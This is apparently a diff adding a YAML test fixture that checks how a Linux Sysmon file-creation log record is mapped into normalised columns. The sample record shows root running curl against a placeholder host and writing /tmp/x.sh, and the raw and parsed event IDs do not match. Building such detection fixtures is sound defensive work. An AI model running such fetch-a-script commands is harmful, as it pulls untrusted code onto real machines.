@@ -1,0 +1,72 @@
+mapping: mappings/syslog/sysmon_11.yaml
+artifact: syslog
+cases:
+- name: a file created
+  record:
+    ts: Oct 22 10:11:12
+    host: web01
+    program: sysmon
+    pid: null
+    message: <Event><System><Provider Name="Linux-Sysmon" Guid="{ff032593-a8d3-4f13-b0d6-01fc615a0f97}"/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated
+      SystemTime="2022-10-22T10:11:12.345678000Z"/><EventRecordID>12</EventRecordID><Correlation/><Execution
+      ProcessID="1234" ThreadID="1234"/><Channel>Linux-Sysmon/Operational</Channel><Computer>web01</Computer><Security
+      UserId="0"/></System><EventData><Data Name="RuleName">-</Data><Data Name="ProcessId">4242</Data><Data
+      Name="Image">/usr/bin/curl</Data><Data Name="CommandLine">curl http://203.0.113.9/x</Data><Data
+      Name="User">root</Data><Data Name="ParentProcessId">4000</Data><Data Name="ParentImage">/bin/bash</Data></EventData></Event>
+    log: syslog
+    event: sysmon_11
+    Event:
+      System:
+        Provider:
+          Name: Linux-Sysmon
+        EventID: '11'
+        Version: '5'
+        Level: '4'
+        Task: '1'
+        Opcode: '0'
+        Keywords: '0x8000000000000000'
+        TimeCreated:
+          SystemTime: '2022-10-22T10:11:12.345678000Z'
+        EventRecordID: '12'
+        Correlation: ''
+        Execution:
+          ProcessID: '1234'
+          ThreadID: '1234'
+        Channel: Linux-Sysmon/Operational
+        Computer: web01
+        Security:
+          UserId: '0'
+      EventData:
+        Image: /usr/bin/curl
+        User: root
+        ProcessId: '4242'
+        TargetFilename: /tmp/x.sh
+  expect:
+    host: web01
+    channel: syslog
+    event_code: sysmon_11
+    lane: file
+    event_type: file_create
+    columns:
+      actor_account: root
+      process_path: /usr/bin/curl
+      process_name: curl
+      pid: 4242
+      file_path: /tmp/x.sh
+      event_code: sysmon_11
+      event_type: file_create
+    attrs:
+      program: sysmon
+      message: <Event><System><Provider Name="Linux-Sysmon" Guid="{ff032593-a8d3-4f13-b0d6-01fc615a0f97}"/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated
+        SystemTime="2022-10-22T10:11:12.345678000Z"/><EventRecordID>12</EventRecordID><Correlation/><Execution
+        ProcessID="1234" ThreadID="1234"/><Channel>Linux-Sysmon/Operational</Channel><Computer>web01</Computer><Security
+        UserId="0"/></System><EventData><Data Name="RuleName">-</Data><Data Name="ProcessId">4242</Data><Data
+        Name="Image">/usr/bin/curl</Data><Data Name="CommandLine">curl http://203.0.113.9/x</Data><Data
+        Name="User">root</Data><Data Name="ParentProcessId">4000</Data><Data Name="ParentImage">/bin/bash</Data></EventData></Event>
+    summary: 파일 생성 /tmp/x.sh 프로세스 curl
+    times:
+    - - Event.System.TimeCreated.SystemTime
+      - event
+      - '2022-10-22T10:11:12.345678000Z'
+      - utc
+    issues: []
